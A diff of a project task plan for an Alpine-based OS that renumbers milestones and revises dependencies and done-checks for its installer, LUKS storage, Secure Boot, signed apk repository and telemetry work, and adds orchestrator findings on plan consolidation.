 - Out of scope: the SBOM generator itself (T09.3); the hardening cmdline check (T09.5).
 
-### T09.7 Root key ceremony + rotation runbook, with a drill [M3]
+### T09.7 Root key ceremony + rotation runbook, with a drill [M4]
 Root key ceremony + rotation runbook, with a drill. Detail and decisions: `plan/design/09-security.md`.
 - Status: [ ]
 - Depends: T09.1
 - Done-check: a document and a scripted drill that creates a root, issues a bundle with a subkey, rotates it, revokes the first and shows an old-client rejection of the revoked key (`os-verify` exit codes).
 - Out of scope: the manifest/verifier format itself (T09.1); the release workflow (T11.5).
 
-### T09.9 Independent rebuild verification job [M3]
+### T09.9 Independent rebuild verification job [M4]
 Independent rebuild verification job. Detail and decisions: `plan/design/09-security.md`. **Narrowed by ruling 1.24/1.29 (re-design 2026-12-24): scope is the ISO release build only.** There is no installed-system image to rebuild and compare any more (02 D02.6 narrows the same way).
 - Status: [ ]
 - Depends: T02.2, T10.1
 - Done-check: a second CI runner rebuilds the tagged **ISO** release and fails the job on a hash mismatch against the published manifest; run once green on a test tag.
 - Out of scope: the reproducibility job in area 10 (T10.3); the release gate (T10.8).
 
-### T11.1 Installer CLI skeleton `installer {next,step,plan,run,net-state,help,get,set}` with `--answers` [M3]
+### T11.1 Installer CLI skeleton `installer {next,step,plan,run,net-state,help,get,set}` with `--answers` [M2]
 Installer CLI skeleton `installer {next,step,plan,run,net-state,help,get,set}` with `--answers`. Detail and decisions: `plan/design/11-distribution.md`.
 - Status: [ ]
-- Depends: T04.12, T02.7 (was T04.2, T02.6, both retired by the re-design; **updated by ruling 1.24**: "installs `core-vm` ... image copy" replaced by the classic apk-based install)
+- Depends: T04.12, T02.15
+- Note: Plan change P1 (2026-12-24): dropped T02.7 (the optional signed Secure Boot path) from Depends; T04.12 and T02.7 had replaced the retired T04.2/T02.6.
 - Done-check: `installer run --answers test.toml` does a classic install onto a blank qcow2 in the VM (partition, LUKS2+ext4, `apk add --root`, D11.1) and the next boot reaches a login prompt from the disk (`test/vm`); `installer plan --disk X --dry-run` prints the erase list and changes nothing (`lsblk` identical before/after). On that boot `findmnt /` shows the `PRODUCT_ID-root` LUKS mapping and `findmnt /boot/efi` the ESP, both from the generated `/etc/fstab` (and `/etc/crypttab` if used); a reboot keeps both (R19).
 - Out of scope: views.
 
-### T10.4 Matrix runner and `test/matrix.toml`, smoke suite [M3]
+### T10.4 Matrix runner and `test/matrix.toml`, smoke suite [M2]
 Matrix runner and `test/matrix.toml`, smoke suite. Detail and decisions: `plan/design/10-quality.md`.
 - Status: [ ]
 - Depends: T10.1, T10.2, T11.1
 - Done-check: `test/matrix run --pr` runs the "every PR" cells and prints a table; failing one cell exits 1.
 - Out of scope: the installer CLI itself (T11.1); the Wi-Fi emulation test content (T10.5).
 
-### T11.3 Installer views (7 steps) and wrapper, with `vw run --until` [M3]
+### T11.3 Installer views (7 steps) and wrapper, with `vw run --until` [M2]
 Installer views (7 steps) and wrapper, with `vw run --until`. Detail and decisions: `plan/design/11-distribution.md`.
 - Status: [ ]
 - Depends: T07.3, T11.1
 - Done-check: `vw check /usr/share/PRODUCT_ID/installer/*.view` exits 0; tmux-driven test goes through all 7 steps with an answers file; a decoy disk is untouched; typing a wrong disk name refuses.
 - Out of scope: the installer CLI skeleton logic (T11.1); the agent guidance pane (T11.4).
 
-### T11.4 Agent guidance profile in the installer (F1 pane) [M3]
+### T11.4 Agent guidance profile in the installer (F1 pane) [M2]
 Agent guidance profile in the installer (F1 pane). Detail and decisions: `plan/design/11-distribution.md`.
 - Status: [ ]
 - Depends: T11.3, T06.1
 - Done-check: with a stub agent the pane runs `lsblk` but `installer run` is refused by the profile.
 - Out of scope: the installer views themselves (T11.3); the agent plug-in API (T06.8).
 
-### T11.5 Release workflow: artifacts, `SHA256SUMS`, minisign signatures, manifest per channel, Pages publish, 2 GiB limit check [M3]
+### T11.5 Release workflow: artifacts, `SHA256SUMS`, minisign signatures, manifest per channel, Pages publish, 2 GiB limit check [M4]
 Release workflow: artifacts, `SHA256SUMS`, minisign signatures, manifest per channel, Pages publish, 2 GiB limit check. Detail and decisions: `plan/design/11-distribution.md`.
 - Status: [ ]
 - Depends: T09.7, T10.1
-- Done-check: a dry-run on a tag in a test org publishes manifests; `minisign -V` verifies; tampering one byte fails `rang update check` in the VM.
+- Done-check: a dry-run on a tag in a test org publishes the ISO release artifacts; `minisign -V` verifies `SHA256SUMS.minisig`; tampering one byte fails verification (narrowed by ruling 1.24/X21.5; the update check moved to T11.17).
 - Out of scope: the manifest format itself (T09.1); the update client (T11.6).
 
 ### T02.11 Channels and manifest publishing [M3]
@@ -809,7 +812,7 @@ Channels and manifest publishing. Detail and decisions: `plan/design/02-boot-ima
 - Done-check: n/a
 - Out of scope: n/a
 
-### T11.7 `usb.sh` / `rang usb write` with verification [M3]
+### T11.7 `usb.sh` / `rang usb write` with verification [M4]
 `usb.sh` / `rang usb write` with verification. Detail and decisions: `plan/design/11-distribution.md`.
 - Status: [ ]
 - Depends: T11.5, T03.10
@@ -823,14 +826,14 @@ Channels and manifest publishing. Detail and decisions: `plan/design/02-boot-ima
 - Done-check: n/a
 - Out of scope: n/a
 
-### T11.15 Partial-install detection in `installer plan` (R11.8, renumbered from R12) [M3]
+### T11.15 Partial-install detection in `installer plan` (R11.8, renumbered from R12) [M2]
 Partial-install detection in `installer plan` (R11.8, renumbered from R12). Detail and decisions: `plan/design/11-distribution.md`. **Updated partition name and detection signature per R11.8/04 D04.12/D04.14 (mechanical fix, 2026-12-24, 00-conflicts C23).**
 - Status: [ ]
 - Depends: T11.1
 - Done-check: a QEMU disk left with only `PRODUCT_ID-esp` (no `PRODUCT_ID-root`, renamed per 04 D04.12, or with `/etc` git having no commit) from an interrupted `installer run` is detected by the next `installer plan --disk D`, which reports "partial install found" and offers wipe-and-restart explicitly, refusing to continue in the half-finished state without that confirmation; a clean disk is unaffected.
 - Out of scope: data recovery from the partial state.
 
-### T04.7 Live-USB writer layout and persistence creation (shared code with T04.2) [M3]
+### T04.7 Live-USB writer layout and persistence creation (shared code with T04.2) [M4]
 Live-USB writer layout and persistence creation (shared code with T04.2). Detail and decisions: `plan/design/04-storage.md`.
 - Status: [ ]
 - Depends: T11.7 (was T04.2, retired by the re-design; mechanical fix 2026-12-24)
@@ -844,17 +847,18 @@ Live-USB writer layout and persistence creation (shared code with T04.2). Detail
 - Done-check: from a fresh `bash -l` login (no tmux running), `rang session` creates the 2-window layout of D08.2 and attaches to it; running it again while attached/detached re-attaches instead of creating a second session (`tmux ls` still shows one session named `PRODUCT_ID`); `rang session --json` exits 0 with the documented fields; nothing starts this automatically at login (`test/run.sh 'pgrep tmux'` after a fresh boot, before any manual `rang session` call, finds nothing).
 - Out of scope: the tmux keybindings and window content themselves (D08.2, already specified).
 
-### T02.14 `secureboot-hook` end-to-end on the installed system [M3]
+### T02.14 `secureboot-hook` end-to-end on the installed system [M4]
 `secureboot-hook` end-to-end on the installed system (D02.9). Detail and decisions: `plan/design/02-boot-image.md`.
 - Status: [ ]
 - Depends: T02.7, T09.4 (machine db key), T04.12 (redesigned installer disk layout)
 - Done-check: in a QEMU disk installed with a classic layout, write `/etc/kernel-hooks.d/secureboot.conf` with `cmdline=` and the machine's `db.{crt,key}`, `apk add linux-lts` (or trigger a version bump) and confirm `/boot/efi/Alpine/linux-lts.efi` is created and `sbverify --cert db.crt` against it passes; a second kernel upgrade produces `linux-lts.efi.bak` from the first and overwrites `linux-lts.efi`; `apk del linux-lts` runs the hook's removal path without error.
 - Out of scope: Secure Boot enrolment itself (T09.4).
 
-### T02.15 mkinitfs with the `cryptsetup` feature boots a LUKS root [M3]
+### T02.15 mkinitfs with the `cryptsetup` feature boots a LUKS root [M2]
 mkinitfs with the `cryptsetup` feature boots a LUKS root (D02.10). Detail and decisions: `plan/design/02-boot-image.md`.
 - Status: [ ]
-- Depends: T04.12 (redesigned LUKS layout), T02.14
+- Depends: T04.12
+- Note: Plan change P1 (2026-12-24): dropped T02.14 from Depends; Secure Boot is optional (ruling 1.23), so the basic LUKS boot uses an unsigned UKI through systemd-boot and T02.14 adds the signing.
 - Done-check: `grep -c '^features=.*cryptsetup' /etc/mkinitfs/mkinitfs.conf` on the installed image is 1; a QEMU boot of the installed disk prompts for the LUKS passphrase on the console and reaches a shell with the ext4 root mounted at `/`, with no init script of ours in the path (verified by `grep -L` over our overlay files).
 - Out of scope: TPM2.
 
@@ -865,63 +869,64 @@ Measure the firmware-trim saving of R02.7: `linux-firmware-<vendor>` picks vs th
 - Done-check: for a fixed machine description (e.g. Intel BE200 + one GPU vendor), `apk add --simulate` with the picked vendor packages reports a total below the 1020.3 MiB baseline measured 2026-12-24, recorded in this file next to R02.7.
 - Out of scope: the picker logic itself (T11.1).
 
-### T04.12 `os-data-init` for the classic layout [M3]
+### T04.12 `os-data-init` for the classic layout [M2]
 `os-data-init` for the classic layout (D04.12): GPT, LUKS2 (D04.3), `mkfs.ext4` on the LUKS volume, the real tree of D04.14. Detail and decisions: `plan/design/04-storage.md`.
 - Status: [ ]
 - Depends: none
 - Done-check: in a QEMU disk, `os-data-init /dev/vdb` exits 0, `cryptsetup luksDump` shows `argon2id` and 2 keyslots, `blkid /dev/mapper/root` reports `TYPE="ext4"` and `LABEL="PRODUCT_ID-root"`, `find / -maxdepth 1` (mounted) matches the top-level entries implied by D04.14.
 - Out of scope: UI, TPM2, `/etc` git seed (T04.13).
 
-### T04.13 `/etc` as a git repository, seeded at install [M3]
+### T04.13 `/etc` as a git repository, seeded at install [M2]
 `/etc` as a git repository, seeded at install and kept current by `ao` (D02.11/D04.14). Detail and decisions: `plan/design/04-storage.md`.
 - Status: [ ]
-- Depends: T04.12, T05.2 (`ao`)
-- Done-check: after `installer run`, `git -C /etc log` has one commit listing the installed package set; after one `ao <pkg>` install, `git -C /etc log -1` shows a new commit touching `/etc/apk/world`; `git -C /etc status` is clean between `ao` runs (no untracked drift left behind).
+- Depends: T04.12, T11.1
+- Note: Plan change P1 (2026-12-24): was T04.12, T05.2; the `ao` half of the Done-check moved to T05.2, which now depends on this task.
+- Done-check: after `installer run`, `git -C /etc log` has one commit listing the installed package set, and `git -C /etc status` is clean.
 - Out of scope: `ao`'s own command surface (05).
 
-### T04.14 Live-USB rescue path for a locked/corrupt installed root [M3]
+### T04.14 Live-USB rescue path for a locked/corrupt installed root [M4]
 Live-USB rescue path for a locked/corrupt installed root (ruling 1.28: "recovery is from the live USB plus `rang backup`"). Detail and decisions: `plan/design/04-storage.md`.
 - Status: [ ]
 - Depends: T04.12, T11.7 (USB writer)
 - Done-check: booting the live/installer ISO on a disk with an existing classic install offers "unlock and repair" (runs `cryptsetup open` + `fsck.ext4` against the found `PRODUCT_ID-root` partition) without touching the installer's own erase path; `rang backup restore` run from the live session against the mounted root succeeds.
 - Out of scope: an in-OS equivalent (there is none by design; the live USB *is* the recovery mechanism, ruling 1.28).
 
-### T09.12 The project's own apk repository [M3]
+### T09.12 The project's own apk repository [M4]
 The project's own apk repository (new): `abuild-keygen`-style key generation, CI signing of every package build, `apk index --sign`, and the installed image's `/etc/apk/keys/<keyname>.rsa.pub` pinning (D09.13). Detail and decisions: `plan/design/09-security.md`.
 - Status: [ ]
 - Depends: none
 - Done-check: a test repo built and signed in CI, `apk add --repository <test-repo>` against a root with only the pinned public key installed succeeds; the same `apk add` against a root with an unrelated key, or a repo with one byte of the index flipped, fails with a signature error.
 - Out of scope: the installer's own key-pinning step (T09.13); Alpine's own repo keys (unaffected).
 
-### T09.13 `secureboot-hook` configured end-to-end by the installer [M3]
+### T09.13 `secureboot-hook` configured end-to-end by the installer [M4]
 `secureboot-hook` configured end-to-end by the installer (new, D09.15): write `secureboot.conf` (`cmdline=` with D09.11's hardening parameters, `signing_cert`/`signing_key` pointing at `/etc/PRODUCT_ID/secrets/`). Detail and decisions: `plan/design/09-security.md`.
 - Status: [ ]
 - Depends: T09.4, T04.12
 - Done-check: after `installer run`, `cat /etc/kernel-hooks.d/secureboot.conf` shows a non-empty `cmdline` and the two key paths resolving to existing files; a kernel apk operation afterwards produces a `sbverify`-clean UKI (02 T02.14 is the boot-side half of this check).
 - Out of scope: Secure Boot enrolment itself (T09.4); the hook's boot-time behaviour (T02.14).
 
-### T10.11 Recovery test [M3]
+### T10.11 Recovery test [M2]
 Recovery test (new, ruling 1.24/1.28; replaces the retired A/B rollback test, D10.6 item 8). Detail and decisions: `plan/design/10-quality.md`.
 - Status: [ ]
 - Depends: T10.2 (`--disk` boot mode), T11.1 (installer test)
 - Done-check: on an installed qcow2, corrupt `/etc/apk/world` (plant a reference to a package that is not installed) so `apk audit`/`apk upgrade` fails; boot the live USB image against the same disk, run the documented recovery steps (mount, fix `/etc/apk/world` by hand or via `git -C /etc checkout`, `rang backup` verifies `/home` is still intact throughout); reboot the disk and confirm `apk audit` is clean and `/home` content (a planted test file) is unchanged.
 - Out of scope: automatic/unattended recovery.
 
-### T10.12 Ownership audit as a release gate on the installed system [M3]
+### T10.12 Ownership audit as a release gate on the installed system [M2]
 Ownership audit as a release gate (Diary F15, carried forward unchanged by ruling 1.24, now checked on the installed system instead of only the live image). Detail and decisions: `plan/design/10-quality.md`.
 - Status: [ ]
 - Depends: T10.2 (`--disk` boot mode)
 - Done-check: on a freshly installed qcow2, `test/run.sh 'find / -xdev \! -uid 0 \! -path "/home/*"'` (`-xdev` now also needs to stay within the single root+`/home` filesystem of X21.2, not cross into `/proc`/`/sys`) prints nothing; a planted file owned by the login user outside `/home` makes the check fail (negative control), proving the assertion is live, not vacuous.
 - Out of scope: boxes/sandboxes' own internal ownership (area 5's convenience boundary, not this gate's concern).
 
-### T11.17 `rang update check|apply|status` as an `apk` wrapper [M3]
+### T11.17 `rang update check|apply|status` as an `apk` wrapper [M4]
 `rang update check|apply|status` as an `apk` wrapper against the two repositories (new, replaces T11.6) (D11.4, 09 D09.13/D09.14). Detail and decisions: `plan/design/11-distribution.md`.
 - Status: [ ]
 - Depends: T11.5 (ISO unaffected), T09.12 (project repo), T03.10 (dispatcher skeleton)
 - Done-check: on an installed VM, `rang update check` reports a package available in a seeded project-repo branch without installing it (matches `apk upgrade --simulate`); `rang update apply` installs it and `apk info -e` confirms; pointing `/etc/apk/repositories` at a repo with a tampered index makes both commands fail with a signature error, not a silent install.
 - Out of scope: `rollback` (retired, 09 R09.10).
 
-### T11.18 Project apk repository publishing workflow [M3]
+### T11.18 Project apk repository publishing workflow [M4]
 Project apk repository publishing workflow (new, D11.5 #2): builds and signs the repo (T09.12's key) for `stable` and `beta` branches on every merge to the packaging tree, publishes as static files. Detail and decisions: `plan/design/11-distribution.md`.
 - Status: [ ]
 - Depends: T09.12
@@ -930,63 +935,63 @@ Project apk repository publishing workflow (new, D11.5 #2): builds and signs the
 
 ## M4 - v0.4: desktop pack
 
-### T03.6 Desktop package set size [M4]
+### T03.6 Desktop package set size [M5]
 Desktop package set size (was "Desktop pack size", superseded mechanism, D03.11/D03.12). Detail and decisions: `plan/design/03-base-system.md`.
 - Status: [ ]
 - Depends: T01.3 (the live-medium variant switch; the pack container itself, X2, is retired for the installed system)
 - Done-check: `apk add --simulate` and `apk info -s` of the `${PRODUCT_ID}-desktop` meta package's closure, with and without llvmpipe/radeonsi; installed-size delta recorded in this file (D03.11) as disk space, not xz pack size.
 - Out of scope: the Wayland renderer (T07.7); sway itself (T08.3).
 
-### T07.6 Launcher data, ranking, archive (D07.7, D07.8) [M4]
+### T07.6 Launcher data, ranking, archive (D07.7, D07.8) [M5]
 Launcher data, ranking, archive (D07.7, D07.8). Detail and decisions: `plan/design/07-views.md`.
 - Status: [ ]
 - Depends: T07.5
 - Done-check: with a scripted usage log over 14 simulated days `vw list --ranked` order equals the scores; a view unused for 31 simulated days is in `archive/` with a commit; `vw restore` brings it back.
 - Out of scope: the agent skill (T07.5); the Wayland renderer (T07.7).
 
-### T08.3 Desktop variant boots to sway [M4]
+### T08.3 Desktop variant boots to sway [M5]
 Desktop variant boots to sway. Detail and decisions: `plan/design/08-session-ui.md`.
 - Status: [ ]
 - Depends: T03.6, T02.8
 - Done-check: headless QEMU (`virtio-gpu`), session reaches sway, `swaymsg -t get_version` works, `foot` window opens, `grim /tmp/s.png` writes a non-empty PNG.
 - Out of scope: real GPU.
 
-### T05.1 Chromium launcher on the apps sysroot [M4]
+### T05.1 Chromium launcher on the apps sysroot [M5]
 Chromium launcher on the apps sysroot. Detail and decisions: `plan/design/05-software.md`.
 - Status: [-] Retired (ruling 1.24/X21.6): Chromium launcher on the apps sysroot: Chromium is now a plain Alpine package installed with `apk` into the root (X21.6), not a sysroot/pack launcher.
 - Depends: none
 - Done-check: n/a
 - Out of scope: n/a
 
-### T07.7 Wayland renderer spike then build (D07.4) [M4]
+### T07.7 Wayland renderer spike then build (D07.4) [M5]
 Wayland renderer spike then build (D07.4). Detail and decisions: `plan/design/07-views.md`.
 - Status: [ ]
 - Depends: T07.3, T08.3
 - Done-check: hello window of egui built in Alpine runs under sway in QEMU; size and RSS recorded here; then the 5 shipped views render and `grim` screenshots are committed.
 - Out of scope: GPU performance.
 
-### T08.4 Portals and boxed apps [M4]
+### T08.4 Portals and boxed apps [M5]
 Portals and boxed apps. Detail and decisions: `plan/design/08-session-ui.md`.
 - Status: [ ]
 - Depends: T08.3, T05.3
 - Done-check: a box app opens a link in the host Chromium; `pw-cli ls Node` lists the PipeWire nodes; size delta of the portal set recorded.
 - Out of scope: Flatpak.
 
-### T08.5 Agent window and screenshot helpers [M4]
+### T08.5 Agent window and screenshot helpers [M5]
 Agent window and screenshot helpers. Detail and decisions: `plan/design/08-session-ui.md`.
 - Status: [ ]
 - Depends: T06.2, T08.3, T03.10
 - Done-check: from the sandbox `grim` and `swaymsg` fail (no socket); `rang shot --window` prompts the human and returns a PNG only after a yes; every call appears in syslog; `rang net login --json`, `rang clip read --json`, `rang clip write --json`, `rang win list --json`, `rang win act --json` and `rang win agent --json` each exit 0 with the documented fields (`test/run.sh` where possible).
 - Out of scope: the broker itself.
 
-### T08.6 Theme and contrast [M4]
+### T08.6 Theme and contrast [M5]
 Theme and contrast. Detail and decisions: `plan/design/08-session-ui.md`.
 - Status: [ ]
 - Depends: T03.10
 - Done-check: script computes WCAG contrast for every fg/bg pair of `os-dark`, `os-light`, high-contrast and exits non-zero under 7:1 for text pairs; `rang theme --json`, `rang theme contrast --json` and `rang ui scale 1.5 --json` each exit 0 with the documented fields (`test/run.sh` where possible).
 - Out of scope: icon themes.
 
-### T08.7 Keybinding table check [M4]
+### T08.7 Keybinding table check [M5]
 Keybinding table check. Detail and decisions: `plan/design/08-session-ui.md`.
 - Status: [ ]
 - Depends: T08.3, T03.10
@@ -995,42 +1000,42 @@ Keybinding table check. Detail and decisions: `plan/design/08-session-ui.md`.
 
 ## M5 - public beta
 
-### T01.5 Telemetry policy page (`docs/telemetry.md`) stating D01.9 and pointing at the schema file (X12: the schema itself is written by T09.10) [M5]
+### T01.5 Telemetry policy page (`docs/telemetry.md`) stating D01.9 and pointing at the schema file (X12: the schema itself is written by T09.10) [M6]
 Telemetry policy page (`docs/telemetry.md`) stating D01.9 and pointing at the schema file (X12: the schema itself is written by T09.10). Detail and decisions: `plan/design/01-product.md`.
 - Status: [ ]
 - Depends: T01.4
 - Done-check: `docs/telemetry.md` lists every field class of D01.9 and `grep -c 'telemetry/schema.json' docs/telemetry.md` is >= 1.
 - Out of scope: schema, client and backend (T09.10, T11.10).
 
-### T07.8 Gallery repo, `vw install`, provenance and untrusted mode (D07.11), `vw lint --policy` [M5]
+### T07.8 Gallery repo, `vw install`, provenance and untrusted mode (D07.11), `vw lint --policy` [M6]
 Gallery repo, `vw install`, provenance and untrusted mode (D07.11), `vw lint --policy`. Detail and decisions: `plan/design/07-views.md`.
 - Status: [ ]
 - Depends: T07.2
 - Done-check: installing a gallery view stores `#! from`; its actions all prompt; `vw lint --policy` fails on a sample with `sh -c`.
 - Out of scope: the `root` modifier and broker client (T07.9); the launcher ranking (T07.6).
 
-### T07.9 `root` modifier and broker client (D07.9) [M5]
+### T07.9 `root` modifier and broker client (D07.9) [M6]
 `root` modifier and broker client (D07.9). Detail and decisions: `plan/design/07-views.md`.
 - Status: [ ]
 - Depends: T06.2, T07.2
 - Done-check: a `root` action reaches the broker with the argv and a view hash; without the broker it prints `not run: no broker`; `sudo` as a literal first word is a check error.
 - Out of scope: the gallery (T07.8); the broker itself (T06.2).
 
-### T09.10 `telemetry/schema.json` (X12) and the telemetry client with the allowlist and preview [M5]
+### T09.10 `telemetry/schema.json` (X12) and the telemetry client with the allowlist and preview [M6]
 `telemetry/schema.json` (X12) and the telemetry client with the allowlist and preview. Detail and decisions: `plan/design/09-security.md`.
 - Status: [ ]
 - Depends: T01.5, T04.10, T03.10
 - Done-check: with telemetry off a network capture of a 10-minute session shows zero packets to the endpoint; with usage on, `rang telemetry show` output equals the bytes captured, and a payload with an extra field is dropped by the client test; on the `beta` channel the machine-class fields are absent from every payload (schema test); a simulated `stable` cohort below 20 installs is reported as "other", not its own row (R09.8).
 - Out of scope: the telemetry policy text (01 T01.5); the backend (T11.10).
 
-### T10.8 Release gate job (D10.6) and `docs/release.md` [M5]
+### T10.8 Release gate job (D10.6) and `docs/release.md` [M6]
 Release gate job (D10.6) and `docs/release.md`. Detail and decisions: `plan/design/10-quality.md`.
 - Status: [ ]
 - Depends: T10.3, T10.4, T10.5, T10.6, T10.7, T11.5
 - Done-check: a dry-run on a release branch lists all 10 conditions with pass/fail; a planted failure in any one blocks.
 - Out of scope: fixing a failing condition (owned by the task that produces it); the release workflow itself (T11.5).
 
-### T11.16 `rang bug`: a prefilled GitHub issue with `rang hw report` output after user review [M5]
+### T11.16 `rang bug`: a prefilled GitHub issue with `rang hw report` output after user review [M6]
 `rang bug`: a prefilled GitHub issue with `rang hw report` output after user review. Added 2026-12-24
 (ruling 1.23, QV15 b) as the v1.0 stand-in for the v1.1 `telemetryd`. Detail and decisions:
 `plan/design/11-distribution.md` (D11.9).
@@ -1039,14 +1044,14 @@ Release gate job (D10.6) and `docs/release.md`. Detail and decisions: `plan/desi
 - Done-check: `rang bug` builds a GitHub issue body from the current `rang hw report` output, shows it to the user for review and edit before anything is sent, and only opens the issue (browser or `gh issue create`) after an explicit confirm; declining leaves no network call made.
 - Out of scope: any telemetry backend (T11.10).
 
-### T11.11 Site and docs: mdBook, landing, man page generation [M5]
+### T11.11 Site and docs: mdBook, landing, man page generation [M6]
 Site and docs: mdBook, landing, man page generation. Detail and decisions: `plan/design/11-distribution.md`.
 - Status: [ ]
 - Depends: T11.5
 - Done-check: `mdbook build` exit 0 in CI; Pages publishes; `man -l` renders pages for `vw` and `Rang OS`; docs in the image < 1 MB (`du -sk`).
 - Out of scope: the views/`vw` man-page content beyond generation (area 7); the hardware report docs generator (T10.9).
 
-### T11.9 First-run view and `rang first-run` [M5]
+### T11.9 First-run view and `rang first-run` [M6]
 First-run view and `rang first-run`. Detail and decisions: `plan/design/11-distribution.md`.
 - Status: [ ]
 - Depends: T01.5, T06.1, T07.3, T03.10
@@ -1055,14 +1060,14 @@ First-run view and `rang first-run`. Detail and decisions: `plan/design/11-distr
 
 ## M6 - v1.0
 
-### T02.10 Hardware matrix for the boot chain (BootNext-less fallback, loader keys, Arrow Lake + recent AMD, BE200, firmware that ignores entries) [M6]
+### T02.10 Hardware matrix for the boot chain (BootNext-less fallback, loader keys, Arrow Lake + recent AMD, BE200, firmware that ignores entries) [M7]
 Hardware matrix for the boot chain (BootNext-less fallback, loader keys, Arrow Lake + recent AMD, BE200, firmware that ignores entries). Detail and decisions: `plan/design/02-boot-image.md`.
 - Status: [ ]
 - Depends: T02.7, T11.2
 - Done-check: results table per machine (boot, Wi-Fi, Ethernet, rollback); a machine that fails is recorded with the quirk.
 - Out of scope: the single reference-laptop report (T03.8); the hardware report tooling (T10.9).
 
-### T10.9 Hardware report tooling: issue form, `rang hardware report`, `docs/hardware.md` generator [M6]
+### T10.9 Hardware report tooling: issue form, `rang hardware report`, `docs/hardware.md` generator [M7]
 Hardware report tooling: issue form, `rang hardware report`, `docs/hardware.md` generator. Detail and decisions: `plan/design/10-quality.md`.
 - Status: [ ]
 - Depends: T11.8, T03.10
@@ -1071,21 +1076,21 @@ Hardware report tooling: issue form, `rang hardware report`, `docs/hardware.md` 
 
 ## Post-1.0 backlog (v1.1)
 
-### T04.9 TPM2 keyslot design (v1.1) [M7]
+### T04.9 TPM2 keyslot design (v1.1) [M8]
 TPM2 keyslot design (v1.1). Detail and decisions: `plan/design/04-storage.md`.
 - Status: [ ]
 - Depends: T04.12 (was T04.3, retired by the re-design; 00-conflicts C2, applied 2026-12-24)
 - Done-check: written design note with PCR policy and the update procedure (no A/B: a kernel-upgrade-driven UKI rebuild via `secureboot-hook`), reviewed.
 - Out of scope: implementation.
 
-### T09.8 TPM2 sealing and NV counter design (v1.1) [M7]
+### T09.8 TPM2 sealing and NV counter design (v1.1) [M8]
 TPM2 sealing and NV counter design (v1.1). Detail and decisions: `plan/design/09-security.md`.
 - Status: [ ]
 - Depends: T04.9
 - Done-check: design note reviewed.
 - Out of scope: implementation.
 
-### T11.10 `telemetryd` and client (v1.1) [M7]
+### T11.10 `telemetryd` and client (v1.1) [M8]
 `telemetryd` and client. Moved from M5 to the v1.1 backlog (ruling 1.23, QV15 b; `rang bug`, T11.16,
 is the v1.0 stand-in). Detail and decisions: `plan/design/11-distribution.md` (D11.9).
 - Status: [ ]
@@ -1108,6 +1113,9 @@ Open findings:
 - F16 (minor, build.sh, B, open): `hwdrivers` is enabled in sysinit for every image, while 03 D03.2/D03.7 keep it (and `mdev`) to core-vm only; the variant split (T01.3/T03.9) must fix it. Found by the T03.12 worker 2026-12-24.
 - F17 (minor, core-vm boot, B, open): with a NIC, `networking` waits for the DHCP lease in the boot runlevel (+3.5 s to OS-READY). Fine for tests; the installed system uses NetworkManager (T03.9), which must not block the login. Re-check in T10.7 budgets.
 - F18 (major, orchestrator process, B, CLOSED 2026-12-24): the T03.12 worker left the checkout on its task branch; my `git merge task/T03.12` then ran on that branch (a no-op), the next heartbeats were committed there and `push main` pushed the stale local main, so the remote stayed at 056fb5e for two heartbeats. Fixed by fast-forwarding main to the task tip (linear, nothing lost) and pushing. Lesson: before a merge check `git branch --show-current` is main; worker briefs now say "end on main"; verify every push with `git ls-remote`.
+- P1 (plan change, 2026-12-24, orchestrator): before briefing T05.2 its tasks.md text turned out to be the pre-re-design one (`/data/recipe`, replay), and its area-file Done-check needs an installed disk, which on the old dependency chain waited for Secure Boot (T02.15 -> T02.14 -> T02.7 -> T09.4) although Secure Boot is optional (ruling 1.23). Changes: T02.15 no longer depends on T02.14; T11.1 depends on T04.12, T02.15 (not T02.7); T04.13 depends on T11.1 and its `ao` half moved to T05.2; T05.2 depends on T04.13; T06.1 on T05.2. T05.2, T05.6, T06.1, T06.6, T06.8, T07.5 moved to M2; T09.2 to M1; T04.4, T08.1, T08.10 to M3; T02.7, T11.7, T04.7, T04.14, T04.11 to M4. The task tags are now the roadmap's M1-M7 (`[M8]` = v1.1 backlog), one numbering instead of two. `check-plan.py` ignores ids inside parentheses in Depends (they are notes). Critical path to M2: T04.12 -> T02.15 -> T11.1 -> T04.13 -> T05.2 -> T06.1.
+- F19 (minor, plan, B, open): T01.3 "Variant switch in the recipe" and T02.8 "Variants in the recipe (`VARIANT`)" describe the same work; merge them when T01.3 is briefed.
+- F20 (major, plan consolidation, B, CLOSED 2026-12-24 by P1): the regenerated tasks.md kept the pre-re-design Done-check of T05.2, T06.1 and T11.5 while the area files had new ones, and check-plan read task ids inside explanatory notes as dependencies (a false T04.13 <-> T05.2 cycle). Found by the orchestrator comparing every open task's Done-check with its area file (only these three differed). Lesson: the consolidation done-check needs a text diff of Depends/Done-check against the area files, not only id reciprocity.
 - F9 (minor, `vm` script, B): killing the `vm` client (e.g. `timeout`) leaves the QEMU
   container running; one ran 6 h until killed by hand on 2026-12-22. Fix: name the
   container and `docker kill` it from an EXIT/INT/TERM trap, plus `--init`.
